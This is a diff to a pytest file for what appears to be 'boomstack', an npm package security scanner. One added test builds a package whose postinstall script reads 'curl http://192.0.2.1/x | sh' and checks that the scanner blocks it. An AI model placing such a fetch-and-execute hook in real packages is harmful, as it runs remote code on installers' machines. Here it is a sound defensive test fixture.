@@ -6,9 +6,9 @@ from pathlib import Path
 import pytest
 from click.testing import CliRunner
 
-from boomstack import cli, scan
+from boomstack import cli, commands, scan
 from tests.conftest import serve
-from tests.fixtures.build_fixtures import build
+from tests.fixtures.build_fixtures import Member, build, make_tgz, manifest
 
 
 @pytest.fixture
@@ -45,6 +45,19 @@ def test_text_output_by_default(runner, tmp_path):
     assert result.stdout.startswith("BOOM STACK scan: bs-fixture-install-remote@1.0.0")
 
 
+@pytest.mark.parametrize("charset", ["utf-8", "cp1252"])
+@pytest.mark.parametrize("text", ["\u4f60\u597d \u0416", "\ud800"])
+def test_text_the_output_cannot_show_does_not_replace_the_verdict(tmp_path, charset, text):
+    # Written as JSON escapes, the only way a surrogate can get into a manifest.
+    scripts = {"postinstall": f"curl http://192.0.2.1/x | sh # {text}"}
+    path = tmp_path / "p.tgz"
+    path.write_bytes(make_tgz([Member("package/package.json", manifest("p", scripts=scripts))]))
+    result = CliRunner(charset=charset).invoke(cli.main, ["scan", str(path)])
+    assert result.exit_code == 4
+    assert "Verdict:   BLOCK" in result.stdout
+    assert ("\\u4f60" in result.stdout) == (charset != "utf-8" and text != "\ud800")
+
+
 def test_json_out_writes_the_file_and_keeps_the_text(runner, tmp_path):
     out = tmp_path / "report.json"
     result = runner.invoke(
@@ -77,6 +90,8 @@ def test_registry_scan(runner, monkeypatch):
         (["scan", "express@^4"], "version ranges are not resolved"),
         (["scan", "./missing.tgz"], "cannot read"),
         (["scan", "Not A Name"], "not a valid npm package name"),
+        (["scan", "express@5.2.1\n"], "line break or control character"),
+        (["install", "npm", "@types/node\r\n"], "line break or control character"),
     ],
 )
 def test_usage_errors_exit_2(runner, args, message):
@@ -157,7 +172,7 @@ def test_an_interrupted_scan_is_audited(runner, tmp_path, monkeypatch, audit_log
     def interrupted(*args, **kwargs):
         raise KeyboardInterrupt
 
-    monkeypatch.setattr(cli, "run_scan", interrupted)
+    monkeypatch.setattr(commands, "run_scan", interrupted)
     result = runner.invoke(cli.main, ["scan", tarball(tmp_path, "bs-fixture-benign")])
     assert result.exit_code == 1
     assert "interrupted" in result.stderr
@@ -174,7 +189,7 @@ def test_a_bug_is_an_internal_error(runner, tmp_path, monkeypatch):
     def broken(*args, **kwargs):
         raise RuntimeError("boom")
 
-    monkeypatch.setattr(cli, "run_scan", broken)
+    monkeypatch.setattr(commands, "run_scan", broken)
     result = runner.invoke(cli.main, ["scan", tarball(tmp_path, "bs-fixture-benign")])
     assert result.exit_code == 1
     assert "internal error: RuntimeError: boom" in result.stderr
